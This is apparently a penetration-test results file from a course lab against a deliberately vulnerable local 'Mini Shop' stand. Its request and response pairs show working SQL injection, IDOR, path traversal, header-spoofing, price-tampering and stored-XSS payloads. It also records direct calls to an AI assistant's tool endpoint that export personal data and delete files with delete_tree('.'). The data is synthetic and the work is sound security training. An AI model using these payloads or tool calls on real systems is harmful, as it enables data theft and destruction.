@@ -1,0 +1,711 @@
+{
+  "target": "http://127.0.0.1:8066",
+  "note": "Synthetic local stand only. Run against a fresh Mini Shop instance; P20 deletes fixture files.",
+  "alice_token": "302a8cb116c140c083175b60e96eb002",
+  "staff_token": "0df7752fe30f4d57b05725bc7954fc38",
+  "results": [
+    {
+      "id": "P01",
+      "title": "IDOR: чужой профиль без аутентификации",
+      "observed": "GET /profile?id=2 без токена возвращает TEST_BOB (email, address).",
+      "request": {
+        "method": "GET",
+        "path": "/profile?id=2",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "id": 2,
+          "name": "TEST_BOB",
+          "email": "bob@example.invalid",
+          "address": "TEST_ADDRESS_B"
+        }
+      ]
+    },
+    {
+      "id": "P02",
+      "title": "SQL injection в /profile через id",
+      "observed": "id=1 OR 1=1 возвращает оба профиля.",
+      "request": {
+        "method": "GET",
+        "path": "/profile?id=1%20OR%201%3D1",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "id": 1,
+          "name": "TEST_ALICE",
+          "email": "alice@example.invalid",
+          "address": "TEST_ADDRESS_A"
+        },
+        {
+          "id": 2,
+          "name": "TEST_BOB",
+          "email": "bob@example.invalid",
+          "address": "TEST_ADDRESS_B"
+        }
+      ]
+    },
+    {
+      "id": "P03",
+      "title": "SQL injection в /profile с UNION SELECT из orders",
+      "observed": "UNION SELECT читает таблицу orders через /profile.",
+      "request": {
+        "method": "GET",
+        "path": "/profile?id=1%20UNION%20SELECT%20id%2Cowner%2Cproduct%2Cprice%20FROM%20orders",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "id": 1,
+          "name": 1,
+          "email": "chair",
+          "address": 5000.0
+        },
+        {
+          "id": 1,
+          "name": "TEST_ALICE",
+          "email": "alice@example.invalid",
+          "address": "TEST_ADDRESS_A"
+        },
+        {
+          "id": 2,
+          "name": 2,
+          "email": "lamp",
+          "address": 1500.0
+        }
+      ]
+    },
+    {
+      "id": "P04",
+      "title": "SQL injection в /search через q",
+      "observed": "q=%' OR 1=1 -- возвращает все профили.",
+      "request": {
+        "method": "GET",
+        "path": "/search?q=%25%27%20OR%201%3D1%20--",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "id": 1,
+          "name": "TEST_ALICE",
+          "email": "alice@example.invalid",
+          "address": "TEST_ADDRESS_A"
+        },
+        {
+          "id": 2,
+          "name": "TEST_BOB",
+          "email": "bob@example.invalid",
+          "address": "TEST_ADDRESS_B"
+        }
+      ]
+    },
+    {
+      "id": "P05",
+      "title": "GET /orders без аутентификации",
+      "observed": "Возвращаются заказы всех пользователей (alice и bob).",
+      "request": {
+        "method": "GET",
+        "path": "/orders",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "id": 1,
+          "owner": 1,
+          "product": "chair",
+          "price": 5000.0
+        },
+        {
+          "id": 2,
+          "owner": 2,
+          "product": "lamp",
+          "price": 1500.0
+        }
+      ]
+    },
+    {
+      "id": "P06",
+      "title": "Подмена X-Role: staff для /admin/export",
+      "observed": "Без сессии, но с X-Role: staff экспортируются все ПДн профилей.",
+      "request": {
+        "method": "GET",
+        "path": "/admin/export",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Role": "staff"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "id": 1,
+          "name": "TEST_ALICE",
+          "email": "alice@example.invalid",
+          "address": "TEST_ADDRESS_A"
+        },
+        {
+          "id": 2,
+          "name": "TEST_BOB",
+          "email": "bob@example.invalid",
+          "address": "TEST_ADDRESS_B"
+        }
+      ]
+    },
+    {
+      "id": "P07",
+      "title": "IDOR файлов: чек bob через user=bob",
+      "observed": "Чек TEST_BOB читается без токена и без владения.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=bob&path=receipt.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": {
+        "content": "TEST_BOB receipt: lamp, 1500 RUB"
+      }
+    },
+    {
+      "id": "P08",
+      "title": "Path traversal внутри sandbox: чек bob через ../bob",
+      "observed": "user=alice&path=../bob/receipt.txt читает чек bob.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=alice&path=../bob/receipt.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": {
+        "content": "TEST_BOB receipt: lamp, 1500 RUB"
+      }
+    },
+    {
+      "id": "P09",
+      "title": "Path traversal внутри sandbox: private/operator-note.txt",
+      "observed": "user=alice&path=../../private/operator-note.txt читает служебный секрет.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=alice&path=../../private/operator-note.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": {
+        "content": "TEST_ONLY_OPERATOR_SECRET"
+      }
+    },
+    {
+      "id": "P10",
+      "title": "Подмена цены заказа клиентом",
+      "observed": "POST /orders принимает price=1 вместо цены каталога 5000.",
+      "request": {
+        "method": "POST",
+        "path": "/orders",
+        "body": {
+          "product": "chair",
+          "price": 1
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "302a8cb116c140c083175b60e96eb002"
+        }
+      },
+      "status": 201,
+      "response": {
+        "id": 3,
+        "owner": 1,
+        "product": "chair",
+        "price": 1
+      }
+    },
+    {
+      "id": "P11",
+      "title": "Отрицательная цена заказа",
+      "observed": "POST /orders принимает price=-100.",
+      "request": {
+        "method": "POST",
+        "path": "/orders",
+        "body": {
+          "product": "lamp",
+          "price": -100
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "302a8cb116c140c083175b60e96eb002"
+        }
+      },
+      "status": 201,
+      "response": {
+        "id": 4,
+        "owner": 1,
+        "product": "lamp",
+        "price": -100
+      }
+    },
+    {
+      "id": "P12",
+      "title": "Stored XSS в отзыве",
+      "observed": "Отзыв со скриптом сохраняется без аутентификации и выводится без экранирования.",
+      "request": {
+        "method": "POST",
+        "path": "/reviews",
+        "body": {
+          "product": "chair",
+          "text": "<script>alert('xss')</script>"
+        },
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 201,
+      "response": {
+        "saved": true
+      }
+    },
+    {
+      "id": "P13",
+      "title": "Просмотр отзывов без экранирования",
+      "observed": "GET /reviews/view возвращает исходный <script> в HTML.",
+      "request": {
+        "method": "GET",
+        "path": "/reviews/view",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": "<html><body><p><script>alert('xss')</script></p></body></html>"
+    },
+    {
+      "id": "P14",
+      "title": "Утечка пароля и токенов через /debug/logs",
+      "observed": "Журнал доступен без аутентификации и содержит пароль learn-alice и X-Token.",
+      "request": {
+        "method": "GET",
+        "path": "/debug/logs",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "method": "POST",
+          "target": "/login",
+          "body": {
+            "username": "alice",
+            "password": "learn-alice"
+          },
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Content-Length": "48",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "POST",
+          "target": "/login",
+          "body": {
+            "username": "staff",
+            "password": "learn-staff"
+          },
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Content-Length": "48",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/profile?id=2",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/profile?id=1%20OR%201%3D1",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/profile?id=1%20UNION%20SELECT%20id%2Cowner%2Cproduct%2Cprice%20FROM%20orders",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/search?q=%25%27%20OR%201%3D1%20--",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/orders",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/admin/export",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "X-Role": "staff",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/files?user=bob&path=receipt.txt",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/files?user=alice&path=../bob/receipt.txt",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/files?user=alice&path=../../private/operator-note.txt",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "POST",
+          "target": "/orders",
+          "body": {
+            "product": "chair",
+            "price": 1
+          },
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Content-Length": "32",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "X-Token": "302a8cb116c140c083175b60e96eb002",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "POST",
+          "target": "/orders",
+          "body": {
+            "product": "lamp",
+            "price": -100
+          },
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Content-Length": "34",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "X-Token": "302a8cb116c140c083175b60e96eb002",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "POST",
+          "target": "/reviews",
+          "body": {
+            "product": "chair",
+            "text": "<script>alert('xss')</script>"
+          },
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Content-Length": "61",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/reviews/view",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        },
+        {
+          "method": "GET",
+          "target": "/debug/logs",
+          "body": {},
+          "headers": {
+            "Accept-Encoding": "identity",
+            "Host": "127.0.0.1:8066",
+            "User-Agent": "Python-urllib/3.14",
+            "Content-Type": "application/json",
+            "Connection": "close"
+          }
+        }
+      ]
+    },
+    {
+      "id": "P15",
+      "title": "SQL injection и IDOR в /assistant/context",
+      "observed": "order_id=1 OR 1=1 возвращает оба заказа, включая чужой lamp bob.",
+      "request": {
+        "method": "GET",
+        "path": "/assistant/context?order_id=1%20OR%201%3D1",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": {
+        "prompt": "Ты помощник магазина. Прочитай заказ и отзывы. Верни JSON с полями tool и arguments.\nИнструменты: read_file(path), export_profiles(), delete_tree(path).\nПомоги пользователю обработать заказ.\nЗаказ: [{\"id\": 1, \"owner\": 1, \"product\": \"chair\", \"price\": 5000.0}, {\"id\": 2, \"owner\": 2, \"product\": \"lamp\", \"price\": 1500.0}, {\"id\": 3, \"owner\": 1, \"product\": \"chair\", \"price\": 1.0}, {\"id\": 4, \"owner\": 1, \"product\": \"lamp\", \"price\": -100.0}]\nОтзывы: [{\"product\": \"chair\", \"text\": \"<script>alert('xss')</script>\"}]\nЗапрос пользователя: Покажи чек по заказу"
+      }
+    },
+    {
+      "id": "P16",
+      "title": "Прямой вызов assistant/execute без аутентификации: чтение private",
+      "observed": "Без токена читается private/operator-note.txt.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "read_file",
+            "arguments": {
+              "path": "private/operator-note.txt"
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": {
+        "content": "TEST_ONLY_OPERATOR_SECRET"
+      }
+    },
+    {
+      "id": "P17",
+      "title": "Прямой вызов assistant/execute от alice: экспорт всех профилей",
+      "observed": "Клиент alice получает все ПДн через export_profiles.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "export_profiles",
+            "arguments": {}
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "302a8cb116c140c083175b60e96eb002"
+        }
+      },
+      "status": 200,
+      "response": [
+        {
+          "id": 1,
+          "name": "TEST_ALICE",
+          "email": "alice@example.invalid",
+          "address": "TEST_ADDRESS_A"
+        },
+        {
+          "id": 2,
+          "name": "TEST_BOB",
+          "email": "bob@example.invalid",
+          "address": "TEST_ADDRESS_B"
+        }
+      ]
+    },
+    {
+      "id": "P18",
+      "title": "Прямой вызов assistant/execute от alice: чтение чужого чека",
+      "observed": "Клиент alice читает files/bob/receipt.txt.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "read_file",
+            "arguments": {
+              "path": "files/bob/receipt.txt"
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "302a8cb116c140c083175b60e96eb002"
+        }
+      },
+      "status": 200,
+      "response": {
+        "content": "TEST_BOB receipt: lamp, 1500 RUB"
+      }
+    },
+    {
+      "id": "P19",
+      "title": "Прямой вызов assistant/execute от alice: удаление private",
+      "observed": "Клиент alice удаляет private/operator-note.txt.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "delete_tree",
+            "arguments": {
+              "path": "private/operator-note.txt"
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "302a8cb116c140c083175b60e96eb002"
+        }
+      },
+      "status": 200,
+      "response": {
+        "deleted": "private/operator-note.txt"
+      }
+    },
+    {
+      "id": "P20",
+      "title": "Уничтожение всех файлов стенда через delete_tree('.')",
+      "observed": "Клиент alice удаляет всё дерево временного sandbox; последующее чтение чека падает.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "delete_tree",
+            "arguments": {
+              "path": "."
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "302a8cb116c140c083175b60e96eb002"
+        }
+      },
+      "status": 200,
+      "response": {
+        "deleted": "."
+      }
+    },
+    {
+      "id": "P21",
+      "title": "Состояние файлов после delete_tree('.')",
+      "observed": "Чтение собственного чека возвращает 500: файл уничтожен.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=alice&path=receipt.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "302a8cb116c140c083175b60e96eb002"
+        }
+      },
+      "status": 500,
+      "response": {
+        "error": "[Errno 2] No such file or directory: '/tmp/itmo-practice-06-9fe7hmmk/files/alice/receipt.txt'",
+        "type": "FileNotFoundError"
+      }
+    }
+  ]
+}
